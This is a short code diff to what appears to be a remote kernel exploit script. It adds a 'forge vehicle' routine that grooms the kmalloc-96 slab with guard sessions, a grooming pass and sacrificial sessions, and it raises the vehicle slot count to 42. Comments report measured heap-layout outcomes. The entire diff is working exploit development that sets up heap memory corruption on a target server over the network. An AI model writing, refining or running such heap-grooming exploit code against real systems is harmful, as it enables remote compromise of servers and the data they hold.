@@ -396,6 +396,27 @@ class Chain5(Z4.Chain):
         self.sacrifices += 1
         return True
 
+    def new_vehicle(self, tag):
+        """P6 forge vehicle on a clean kmalloc-96 page.
+
+        zf_exploit4.new_vehicle() does a bare CREATE_SESSION; on a dirty cache
+        the 42 slots straddle two pages (measured: 42 slots, 14 pairs, 19
+        vetoed, "two successors share one page offset").  Use the same guard +
+        gi_groom + sacrifice recipe as the victim so the vehicle fills one
+        fresh page and its mark-proven map is a bijection.
+        """
+        if getattr(self, "guard_on", False):
+            try:
+                gsid, _c, _r = self.cn.create_session(
+                    self.p.maxresp_cached, self.p.victim_slots, "guard")
+                self.guard_sids.append(gsid)
+            except Exception as exc:                          # noqa: BLE001
+                self.log("[G] vehicle guard CREATE failed (%s): continuing", exc)
+        self.gi_groom(label="vehicle")
+        if getattr(self, "sacrifice_on", False):
+            self.sacrifice("vehicle")
+        return super().new_vehicle(tag)
+
     def new_slot_session(self, cached, maxreqs, label):
         if self.guard_on:
             try:
@@ -1710,6 +1731,10 @@ def make_p(a):
               temp_conn_cap=a.temp_conn_cap,
               no_trigger=not a.trigger)
     p = Z4.make_params(a.host, a.port, **kw)
+    # P6 forge vehicle: 12 slots leave 30 foreign objects in the kmalloc-96
+    # page (0-1 disjoint pair, "no usable vehicle left"); 42 slots fill the
+    # page like the victim and yield ~41 mark-proven pairs.
+    p.vehicle_slots = 42
     # TF-C knobs that are not in zf_exploit4.PARAM_SPEC
     p.fill = a.fill
     p.fill_scan = a.fill_scan
